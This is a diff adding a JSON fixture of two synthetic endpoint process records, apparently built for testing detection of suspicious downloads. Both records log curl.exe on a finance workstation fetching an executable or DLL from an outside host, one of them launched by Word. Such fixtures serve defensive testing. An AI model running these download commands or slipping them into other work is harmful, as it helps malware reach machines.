@@ -1,0 +1,34 @@
+[
+ {
+  "Timestamp": "2026-01-12T10:01:00Z",
+  "DeviceId": "a1b2c3d4e5f60718293a4b5c6d7e8f9012345678",
+  "DeviceName": "WS-FIN-07",
+  "ActionType": "ProcessCreated",
+  "FileName": "curl.exe",
+  "FolderPath": "C:\\Windows\\System32\\curl.exe",
+  "ProcessCommandLine": "curl.exe -s -o C:\\Users\\Public\\update.exe http://203.0.113.7/update.exe",
+  "AccountName": "jsmith",
+  "AccountDomain": "CONTOSO",
+  "ProcessVersionInfoOriginalFileName": "curl.exe",
+  "ProcessVersionInfoCompanyName": "Microsoft Corporation",
+  "InitiatingProcessFileName": "cmd.exe",
+  "InitiatingProcessFolderPath": "C:\\Windows\\System32\\cmd.exe",
+  "ReportId": 2473691286
+ },
+ {
+  "Timestamp": "2026-01-12T10:05:00Z",
+  "DeviceId": "a1b2c3d4e5f60718293a4b5c6d7e8f9012345678",
+  "DeviceName": "WS-FIN-07",
+  "ActionType": "ProcessCreated",
+  "FileName": "curl.exe",
+  "FolderPath": "C:\\Windows\\System32\\curl.exe",
+  "ProcessCommandLine": "curl.exe -o %TEMP%\\inv.dll https://files.example.net/inv.dll",
+  "AccountName": "jsmith",
+  "AccountDomain": "CONTOSO",
+  "ProcessVersionInfoOriginalFileName": "curl.exe",
+  "ProcessVersionInfoCompanyName": "Microsoft Corporation",
+  "InitiatingProcessFileName": "winword.exe",
+  "InitiatingProcessFolderPath": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+  "ReportId": 1535948917
+ }
+]
